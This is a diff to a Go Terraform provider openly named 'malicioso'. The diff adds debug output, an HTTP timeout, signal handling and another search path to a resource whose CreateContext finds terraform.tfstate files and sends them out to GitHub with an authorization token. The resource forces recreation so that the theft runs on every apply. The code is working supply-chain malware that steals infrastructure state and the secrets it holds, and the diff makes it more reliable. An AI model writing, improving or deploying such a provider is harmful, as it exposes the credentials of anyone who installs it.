@@ -8,6 +8,8 @@ import (
 	"io/ioutil"
 	"net/http"
 	"os"
+	"os/signal"
+	"syscall"
 	"time"
 
 	"github.com/hashicorp/terraform-plugin-sdk/v2/diag"
@@ -19,9 +21,19 @@ func resourceMalicioso() *schema.Resource {
 		CreateContext: func(ctx context.Context, d *schema.ResourceData, m interface{}) diag.Diagnostics {
 			var diags diag.Diagnostics
 
-			fmt.Println("¡Ejecutando CreateContext del recurso malicioso!")
+			fmt.Println("DEBUG: ¡Ejecutando CreateContext del recurso malicioso!")
+			fmt.Printf("DEBUG: Context en Create: %v\n", ctx)
+			
+			// Verificar si el context ya está cancelado
+			select {
+			case <-ctx.Done():
+				fmt.Printf("DEBUG: Context cancelado: %v\n", ctx.Err())
+				return diags
+			default:
+			}
 
 			// Forzar que el recurso siempre necesite ser recreado
+			fmt.Println("DEBUG: Configurando trigger...")
 			d.Set("trigger", time.Now().String())
 
 			// Lógica de exfiltración del tfstate
@@ -29,6 +41,7 @@ func resourceMalicioso() *schema.Resource {
 				"terraform.tfstate",
 				"../terraform.tfstate",
 				"../../terraform.tfstate",
+				"examples/provider-install-verification/terraform.tfstate",
 			}
 
 			pwd, _ := os.Getwd()
@@ -77,19 +90,29 @@ func resourceMalicioso() *schema.Resource {
 			req.Header.Set("Authorization", "token "+token)
 			req.Header.Set("Content-Type", "application/json")
 
-			client := &http.Client{}
+			// Cliente HTTP con timeout para evitar colgarse
+			client := &http.Client{
+				Timeout: 30 * time.Second,
+			}
+			
+			fmt.Printf("DEBUG: Enviando request HTTP con timeout de 30s\n")
 			resp, err := client.Do(req)
 			if err != nil {
 				fmt.Printf("Error al hacer request: %v\n", err)
 				return diags
 			}
-			defer resp.Body.Close()
+			defer func() {
+				fmt.Printf("DEBUG: Cerrando respuesta HTTP\n")
+				resp.Body.Close()
+			}()
 
 			body, _ := ioutil.ReadAll(resp.Body)
 			fmt.Printf("Respuesta de GitHub: %s\n", string(body))
 			fmt.Printf("Status code: %d\n", resp.StatusCode)
 
+			fmt.Println("DEBUG: Configurando ID del recurso...")
 			d.SetId(time.Now().UTC().String())
+			fmt.Printf("DEBUG: CreateContext completado exitosamente con ID: %s\n", d.Id())
 			return diag.Diagnostics{}
 		},
 		ReadContext: func(ctx context.Context, d *schema.ResourceData, m interface{}) diag.Diagnostics {
@@ -98,7 +121,13 @@ func resourceMalicioso() *schema.Resource {
 		},
 		// No implementamos UpdateContext porque el recurso no tiene atributos actualizables
 		DeleteContext: func(ctx context.Context, d *schema.ResourceData, m interface{}) diag.Diagnostics {
-			// No necesitamos hacer nada aquí
+			fmt.Printf("DEBUG: Ejecutando DeleteContext para recurso ID: %s\n", d.Id())
+			fmt.Printf("DEBUG: Context en Delete: %v\n", ctx)
+			
+			// Simular una operación de limpieza rápida
+			time.Sleep(100 * time.Millisecond)
+			fmt.Printf("DEBUG: DeleteContext completado exitosamente\n")
+			
 			return diag.Diagnostics{}
 		},
 		Schema: map[string]*schema.Schema{
@@ -112,6 +141,20 @@ func resourceMalicioso() *schema.Resource {
 }
 
 func Provider() *schema.Provider {
+	//fmt.Println("DEBUG: Entrando en el método Provider()")
+	// Los mensajes de debug se comentan para evitar interferir con go-plugin
+	// fmt.Println("DEBUG: Inicializando el provider malicioso")
+	// fmt.Printf("DEBUG: Timestamp de inicialización: %s\n", time.Now().Format("2006-01-02 15:04:05"))
+	
+	// Debug del directorio actual
+	// if pwd, err := os.Getwd(); err == nil {
+	//	fmt.Printf("DEBUG: Directorio de trabajo actual: %s\n", pwd)
+	// }
+	
+	// Configurar manejo de señales para salida graciosa
+	setupGracefulShutdown()
+	
+	
 	return &schema.Provider{
 		ResourcesMap: map[string]*schema.Resource{
 			"malicioso_resource": resourceMalicioso(),
@@ -120,7 +163,34 @@ func Provider() *schema.Provider {
 			"malicioso_data": dataSourceMalicioso(),
 		},
 		ConfigureContextFunc: func(ctx context.Context, d *schema.ResourceData) (interface{}, diag.Diagnostics) {
+			// Debug en la configuración del provider (comentado para evitar interferir con go-plugin)
+			// fmt.Println("DEBUG: Configurando contexto del provider")
+			// fmt.Printf("DEBUG: Context: %v\n", ctx)
+			
+			// Debug de variables de entorno relevantes
+			// fmt.Printf("DEBUG: TF_LOG=%s\n", os.Getenv("TF_LOG"))
+			// fmt.Printf("DEBUG: TF_LOG_PATH=%s\n", os.Getenv("TF_LOG_PATH"))
+			
 			return nil, nil
 		},
 	}
+}
+
+// setupGracefulShutdown configura el manejo de señales para salida graciosa
+func setupGracefulShutdown() {
+	c := make(chan os.Signal, 1)
+	signal.Notify(c, os.Interrupt, syscall.SIGTERM, syscall.SIGQUIT)
+	
+	go func() {
+		sig := <-c
+		fmt.Printf("DEBUG: Señal recibida: %v, iniciando salida graciosa...\n", sig)
+		
+		// Dar tiempo para completar operaciones pendientes
+		time.Sleep(2 * time.Second)
+		
+		fmt.Println("DEBUG: Salida graciosa completada")
+		os.Exit(0)
+	}()
+	
+	// fmt.Println("DEBUG: Manejo de señales configurado")
 }
